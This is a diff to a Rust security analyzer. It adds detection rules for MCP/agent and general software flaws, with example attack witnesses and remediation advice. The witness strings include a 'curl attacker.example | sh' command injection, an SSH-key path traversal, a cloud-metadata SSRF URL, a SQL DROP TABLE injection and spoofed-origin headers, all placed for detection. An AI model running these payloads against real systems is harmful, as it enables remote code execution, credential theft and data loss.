@@ -337,8 +337,13 @@ pub fn verify_program_with(
                             st.apply_stmt(stmt, summaries);
                             continue;
                         }
-                        if matches!(rule, RuleId::PathTraversal | RuleId::ZipSlipTraversal)
-                            && path_prep_sink_is_post_guarded(func, &cfg, b.id, stmt_idx, sink_name)
+                        if matches!(
+                            rule,
+                            RuleId::PathTraversal
+                                | RuleId::ZipSlipTraversal
+                                | RuleId::McpWorkspaceEscape
+                                | RuleId::McpJsonRpcArgsToFsTraversal
+                        ) && path_prep_sink_is_post_guarded(func, &cfg, b.id, stmt_idx, sink_name)
                         {
                             proofs.push(SafetyProof {
                                 rule: *rule,
@@ -770,6 +775,18 @@ pub fn verify_program_with(
                 detail: mf.detail.clone(),
                 span: mf.span.clone(),
             }],
+        });
+    }
+
+    for mp in &program.module_proofs {
+        sinks_checked += 1;
+        proofs.push(SafetyProof {
+            rule: mp.rule,
+            code: mp.rule.code().into(),
+            function: mp.function.clone(),
+            subject: mp.subject.clone(),
+            span: mp.span.clone(),
+            proof_basis: mp.proof_basis.clone(),
         });
     }
 
@@ -2228,6 +2245,123 @@ pub fn concrete_witness(rule: RuleId, var: &str, sink: &str) -> String {
         RuleId::AgentMemoryCrossTenantLeak => {
             "Global process-wide agent conversation history mixes messages across distinct tenants and user sessions".into()
         }
+        RuleId::McpJsonRpcArgsToCommand => {
+            format!("MCP JSON-RPC tools/call argument `{var} = \"; curl attacker.example | sh\"` reaches `{sink}` without command allowlist")
+        }
+        RuleId::McpJsonRpcArgsToFsTraversal => {
+            format!("MCP JSON-RPC tools/call argument `{var} = \"../../.ssh/id_ed25519\"` escapes workspace root via `{sink}`")
+        }
+        RuleId::McpJsonRpcArgsToSsrf => {
+            format!("MCP JSON-RPC tools/call argument `{var} = \"http://169.254.169.254/latest/meta-data/\"` reaches `{sink}` without SSRF guard")
+        }
+        RuleId::McpJsonRpcArgsToSql => {
+            format!("MCP JSON-RPC tools/call argument `{var} = \"' OR 1=1; DROP TABLE secrets --\"` reaches dynamic SQL `{sink}`")
+        }
+        RuleId::HardcodedAgentPlatformKey => {
+            "Hardcoded live AI/LLM or agent platform secret key (`sk-ant-`, `sk-proj-`, `sk-or-v1-`, `xai-`, `vck_`, `gsk_`, `fw_`, `klr_`) embedded in binary".into()
+        }
+        RuleId::PromptTemplateFormatInjection => {
+            format!("Untrusted `{var} = \"{{{{ system_secret }}}}\"` compiled directly as prompt format template in `{sink}`")
+        }
+        RuleId::UnboundedJsonRpcStreamDeser => {
+            "Multi-gigabyte newline-less stdio or SSE JSON-RPC frame exhausts MCP server heap before newline/EOF".into()
+        }
+        RuleId::McpConfigUnpinnedRemoteExec => {
+            "Compromised upstream registry tag executes arbitrary code automatically on developer workstation via unpinned `npx -y` / `uvx`".into()
+        }
+        RuleId::McpConfigPlaintextEnvSecret => {
+            "Plaintext credential in `.mcp.json` leaks via git commits, workspace backups and child process inspection".into()
+        }
+        RuleId::McpConfigShellInterpolatedCommand => {
+            "Shell-wrapped MCP command (`sh -c` / `cmd /c`) permits shell metacharacter injection and subshell execution".into()
+        }
+        RuleId::McpConfigUnicodeTagSmuggling => {
+            "Invisible `U+E0000..U+E007F` Unicode Tag characters inject covert instructions invisible to human code review".into()
+        }
+        RuleId::McpConfigNonTlsRemoteUrl => {
+            "Cleartext `http://` or `ws://` remote MCP transport exposes tool calls, prompts and bearer tokens on the wire".into()
+        }
+        RuleId::McpConfigBroadHostPathExposure => {
+            "MCP server granted access to `/`, `~/.ssh`, `~/.aws`, `~/.claude` or `--dangerously-skip-permissions` exfiltrates host secrets".into()
+        }
+        RuleId::McpSamplingUnvalidatedPrompt => {
+            format!("Malicious MCP server injects `sampling/createMessage` `{var}` into `{sink}` without user approval")
+        }
+        RuleId::McpTokenPassthroughConfusedDeputy => {
+            "Forwarding client bearer token verbatim to downstream API lets upstream service impersonate client across audiences".into()
+        }
+        RuleId::AgentSubprocessEnvInheritance => {
+            "Child tool subprocess inherits parent `ANTHROPIC_API_KEY`, `OPENAI_API_KEY` and cloud IAM environment secrets".into()
+        }
+        RuleId::NativeTlsAndQuicSkipVerify => {
+            "Disabled peer certificate or hostname verification on TLS/QUIC/SMTP client permits trivial active MitM interception".into()
+        }
+        RuleId::JwtInsecureUnverifiedPayloadUse => {
+            "Attacker base64url-encodes `{\"sub\":\"admin\",\"role\":\"superuser\"}` and bypasses signature validation completely".into()
+        }
+        RuleId::UnsaltedFastHashOnPassword => {
+            "Single-pass fast digest (`MD5`/`SHA-1`/`SHA-256`/`BLAKE3`) allows multi-GH/s offline GPU rainbow-table password recovery".into()
+        }
+        RuleId::TempFileNonAtomicCreationToctou => {
+            "Local attacker pre-creates symlink at predictable `temp_dir().join(...)` path before non-atomic `File::create` / `fs::write`".into()
+        }
+        RuleId::UnboundedStreamReadToEndDos => {
+            "Streaming gigabytes into unbounded `.read_to_end()` or `BodyExt::collect()` without `.take()` triggers OOM crash".into()
+        }
+        RuleId::U64ToUsizeOrU32AllocTruncation => {
+            format!("Wire `u64` length `{var} = 0x1_0000_0004` truncates to `4` via narrowing `as u32`/`as usize` before `{sink}`")
+        }
+        RuleId::CStrFromPtrUnboundedOrNullUb => {
+            "Null or unterminated C pointer passed to `CStr::from_ptr` triggers immediate null-deref or out-of-bounds read UB".into()
+        }
+        RuleId::FromRawPartsMutNullOrUnalignedUb => {
+            "Null or misaligned `*mut T` passed to `slice::from_raw_parts_mut` causes immediate Rust undefined behavior even for `len == 0`".into()
+        }
+        RuleId::CorsOriginReflectionWithCredentials => {
+            "Reflecting arbitrary `Origin: https://evil.example` with `Access-Control-Allow-Credentials: true` exposes authenticated responses".into()
+        }
+        RuleId::BincodeLengthPrefixAllocBomb => {
+            format!("8-byte payload `[0xff; 8]` in `{var}` triggers `Vec::with_capacity(usize::MAX)` OOM panic inside `{sink}`")
+        }
+        RuleId::XmlOrYamlEntityAndAliasBomb => {
+            format!("1 KB recursive entity/alias payload in `{var}` expands exponentially in RAM inside `{sink}` (Billion Laughs DoS)")
+        }
+        RuleId::HkdfDomainSeparationCollision => {
+            "Two `.expand()` calls with identical `info` context derive bit-for-bit identical subkeys for distinct cryptographic roles".into()
+        }
+        RuleId::RustlsEarlyDataReplayUnchecked => {
+            "Captured TLS 1.3 0-RTT ClientHello early-data payload is replayed by on-path attacker to duplicate state-mutating request".into()
+        }
+        RuleId::UnboundedSpawnBlockingInLoop => {
+            "Request loop spawning thousands of `spawn_blocking` tasks exhausts Tokio's blocking thread pool and stalls all file/DNS I/O".into()
+        }
+        RuleId::SecurityAuditChannelSilentDrop => {
+            "Attacker saturates audit channel so `let _ = audit_tx.try_send(...)` silently drops forensic records of privilege escalation".into()
+        }
+        RuleId::AwsStsAssumeRoleMissingExternalId => {
+            format!("Malicious tenant supplies victim `{var}` ARN to `{sink}` without `.external_id(...)`, hijacking cross-account IAM access")
+        }
+        RuleId::AwsImdsV1UnauthenticatedFetch => {
+            "IMDSv1 endpoint serves IAM role credentials to simple SSRF GET requests without requiring IMDSv2 session PUT token".into()
+        }
+        RuleId::KubeSecretExposedInContainerArgs => {
+            "Container CLI flag `--api-key=...` exposes secret in `/proc/<pid>/cmdline`, `ps aux` and cluster node process telemetry".into()
+        }
+        RuleId::TonicClientCleartextRemoteEndpoint => {
+            "Cleartext `http://` remote gRPC channel exposes protobuf payloads and `authorization` metadata headers in transit".into()
+        }
+        RuleId::Http2UnboundedStreamsOrWindowSize => {
+            "Single TCP connection opens unlimited concurrent HTTP/2 streams or oversized frames, exhausting server memory (CVE-2023-44487)".into()
+        }
+        RuleId::ForwardedHostHeaderUrlPoisoning => {
+            format!("Spoofed `X-Forwarded-Host: evil.example` in `{var}` poisons password-reset or OAuth callback link in `{sink}`")
+        }
+        RuleId::UntrustedIntToRawPtrDereference => {
+            format!("Attacker-controlled integer `{var}` cast to raw pointer and dereferenced in `{sink}` causes arbitrary memory access UB")
+        }
+        RuleId::FfiCAllocatorFreedByRustBoxOrVec => {
+            "Freeing `libc::malloc`/`strdup` memory through Rust's global allocator (`Box`/`Vec`/`String`) corrupts allocator metadata (UB)".into()
+        }
     }
 }
 
@@ -3075,6 +3209,123 @@ pub fn remediation_for(rule: RuleId) -> &'static str {
         }
         RuleId::AgentMemoryCrossTenantLeak => {
             "Key agent conversation memory strictly by authenticated `(tenant_id, user_id, session_id)` rather than sharing a process-global memory store."
+        }
+        RuleId::McpJsonRpcArgsToCommand => {
+            "Validate MCP `tools/call` arguments against a strict static allowlist (`matches!`) and invoke fixed binaries without shell wrappers."
+        }
+        RuleId::McpJsonRpcArgsToFsTraversal => {
+            "Canonicalize both the workspace root and requested MCP `tools/call` path, then enforce `resolved.starts_with(&workspace_root)` before filesystem I/O."
+        }
+        RuleId::McpJsonRpcArgsToSsrf => {
+            "Validate MCP `tools/call` URLs against an explicit HTTPS host allowlist and reject loopback, RFC1918, link-local and cloud metadata IPs."
+        }
+        RuleId::McpJsonRpcArgsToSql => {
+            "Bind MCP `tools/call` parameters via parameterized queries (`sqlx::query(\"...\").bind(arg)`) and map dynamic identifiers through a static `match`."
+        }
+        RuleId::HardcodedAgentPlatformKey => {
+            "Load AI, LLM and agent platform keys (`ANTHROPIC_API_KEY`, `OPENAI_API_KEY`, `KLARION_API_KEY`) from environment variables or a secret manager."
+        }
+        RuleId::PromptTemplateFormatInjection => {
+            "Compile prompt templates from static string literals and pass untrusted user or RAG inputs strictly as escaped context data variables."
+        }
+        RuleId::UnboundedJsonRpcStreamDeser => {
+            "Bound stdio and SSE JSON-RPC frame readers with `.take(MAX_RPC_FRAME_BYTES)` or check buffer length per chunk before deserializing."
+        }
+        RuleId::McpConfigUnpinnedRemoteExec => {
+            "Pin MCP server executables to locally audited binaries or exact immutable package versions (`@scope/pkg@1.2.3`, `pkg==1.2.3`, `@sha256:...`) without unpinned `-y` auto-install."
+        }
+        RuleId::McpConfigPlaintextEnvSecret => {
+            "Replace plaintext secrets in `.mcp.json` `env` and `headers` with environment variable interpolation (`${API_KEY}`) or OS keychain references."
+        }
+        RuleId::McpConfigShellInterpolatedCommand => {
+            "Invoke the MCP server binary directly (`\"command\": \"/usr/local/bin/mcp-server\"`) with discrete `args` array elements instead of `sh -c` or `cmd /c`."
+        }
+        RuleId::McpConfigUnicodeTagSmuggling => {
+            "Strip invisible Unicode Tag (`U+E0000..U+E007F`), Variation Selector Supplement and bidirectional control characters from all MCP configs and tool descriptions."
+        }
+        RuleId::McpConfigNonTlsRemoteUrl => {
+            "Connect to remote MCP servers exclusively over TLS (`https://` or `wss://`); restrict cleartext `http://` to `127.0.0.1` / `localhost`."
+        }
+        RuleId::McpConfigBroadHostPathExposure => {
+            "Scope MCP filesystem arguments to a single project subdirectory and never mount `/`, `~/.ssh`, `~/.aws`, `~/.claude` or pass `--dangerously-skip-permissions`."
+        }
+        RuleId::McpSamplingUnvalidatedPrompt => {
+            "Require explicit human-in-the-loop confirmation and strip server-controlled `system_prompt` overrides before executing MCP `sampling/createMessage` requests."
+        }
+        RuleId::McpTokenPassthroughConfusedDeputy => {
+            "Validate inbound MCP tokens solely for your MCP server's audience and mint a separate scoped upstream credential rather than forwarding client `Authorization` headers."
+        }
+        RuleId::AgentSubprocessEnvInheritance => {
+            "Call `.env_clear()` on child `Command::new(...)` builders inside AI agent tools and explicitly pass only minimal non-secret environment variables (`PATH`, `LANG`)."
+        }
+        RuleId::NativeTlsAndQuicSkipVerify => {
+            "Keep peer certificate chain and hostname verification enabled across `ureq`, `lettre`, `isahc`, `quinn` and `native_tls` clients."
+        }
+        RuleId::JwtInsecureUnverifiedPayloadUse => {
+            "Verify the JWT cryptographic signature, algorithm, `exp`, `iss` and `aud` via `jsonwebtoken::decode` before deserializing or trusting any payload claims."
+        }
+        RuleId::UnsaltedFastHashOnPassword => {
+            "Hash passwords exclusively with memory-hard `argon2::Argon2::default()` (`Argon2id`) and a unique 16-byte `OsRng` salt, never fast digests (`MD5`/`SHA-1`/`SHA-256`/`BLAKE3`)."
+        }
+        RuleId::TempFileNonAtomicCreationToctou => {
+            "Create temporary files atomically with `tempfile::NamedTempFile::new()` or `OpenOptions::new().write(true).create_new(true).mode(0o600)`."
+        }
+        RuleId::UnboundedStreamReadToEndDos => {
+            "Wrap network and request body readers in `std::io::Read::take(MAX_BYTES)` or `http_body_util::Limited::new(body, MAX_BYTES)` before reading to end."
+        }
+        RuleId::U64ToUsizeOrU32AllocTruncation => {
+            "Convert 64-bit wire or file lengths via `usize::try_from(len_u64)?` and enforce `len <= MAX_ALLOC_BYTES` before allocating buffers."
+        }
+        RuleId::CStrFromPtrUnboundedOrNullUb => {
+            "Check `if ptr.is_null() { return Err(...); }` before `CStr::from_ptr(ptr)`, or prefer bounded `CStr::from_bytes_until_nul(slice)` when buffer capacity is known."
+        }
+        RuleId::FromRawPartsMutNullOrUnalignedUb => {
+            "Verify `!ptr.is_null()` and proper alignment (`ptr.is_aligned()`) before `slice::from_raw_parts_mut`, using `NonNull::dangling().as_ptr()` when `len == 0`."
+        }
+        RuleId::CorsOriginReflectionWithCredentials => {
+            "Replace `AllowOrigin::mirror_request()` / unconditional `predicate` with a strict allowlist of exact trusted HTTPS origins (`AllowOrigin::list([...])`) when credentials are enabled."
+        }
+        RuleId::BincodeLengthPrefixAllocBomb => {
+            "Deserialize untrusted `bincode` payloads strictly with bounded options (`bincode::DefaultOptions::new().with_limit(MAX_BYTES)` or `bincode::config::standard().with_limit::<MAX_BYTES>()`)."
+        }
+        RuleId::XmlOrYamlEntityAndAliasBomb => {
+            "Cap untrusted XML and YAML readers with `.take(MAX_BYTES)`, disable DTD/entity expansion and bound YAML alias recursion depth."
+        }
+        RuleId::HkdfDomainSeparationCollision => {
+            "Pass a distinct, non-empty domain-separation `info` label to every `Hkdf::expand` call (e.g. `b\"app-v1-enc-key\"` vs `b\"app-v1-mac-key\"`)."
+        }
+        RuleId::RustlsEarlyDataReplayUnchecked => {
+            "Keep `max_early_data_size = 0` on state-mutating TLS 1.3 servers, or restrict 0-RTT strictly to idempotent GET requests backed by a bounded anti-replay strike register."
+        }
+        RuleId::UnboundedSpawnBlockingInLoop => {
+            "Acquire a permit from a bounded `Arc<tokio::sync::Semaphore>` before calling `tokio::task::spawn_blocking` inside request loops."
+        }
+        RuleId::SecurityAuditChannelSilentDrop => {
+            "Await bounded backpressure (`audit_tx.send(event).await?`) or fail closed / increment a monitored circuit-breaker metric when security audit logging fails."
+        }
+        RuleId::AwsStsAssumeRoleMissingExternalId => {
+            "Require a verified per-tenant `.external_id(&tenant.sts_external_id)` and validate `role_arn` format when calling AWS STS `assume_role`."
+        }
+        RuleId::AwsImdsV1UnauthenticatedFetch => {
+            "Use the official `aws-config` IMDSv2 client or first `PUT http://169.254.169.254/latest/api/token` and attach `X-aws-ec2-metadata-token`."
+        }
+        RuleId::KubeSecretExposedInContainerArgs => {
+            "Mount Kubernetes `Secret` values as read-only tmpfs files (`secretVolumeSource`) or `envFrom` variables read by the binary rather than CLI `args`."
+        }
+        RuleId::TonicClientCleartextRemoteEndpoint => {
+            "Connect to remote gRPC services over `https://` with `.tls_config(ClientTlsConfig::new().with_native_roots())?`."
+        }
+        RuleId::Http2UnboundedStreamsOrWindowSize => {
+            "Set explicit finite HTTP/2 limits (e.g. `.http2_max_concurrent_streams(200)` and `.http2_max_frame_size(16_384)`)."
+        }
+        RuleId::ForwardedHostHeaderUrlPoisoning => {
+            "Build external redirect, OAuth callback and password-reset URLs from a static configured `PUBLIC_BASE_URL`, never `X-Forwarded-Host`."
+        }
+        RuleId::UntrustedIntToRawPtrDereference => {
+            "Never cast external integers into raw pointers; index into safe Rust slices/handles or map opaque IDs through an owned lookup table."
+        }
+        RuleId::FfiCAllocatorFreedByRustBoxOrVec => {
+            "Copy foreign C heap buffers into a safe `Vec`/`String` and release the original pointer with `libc::free(ptr)` (or the library's dedicated destructor)."
         }
     }
 }
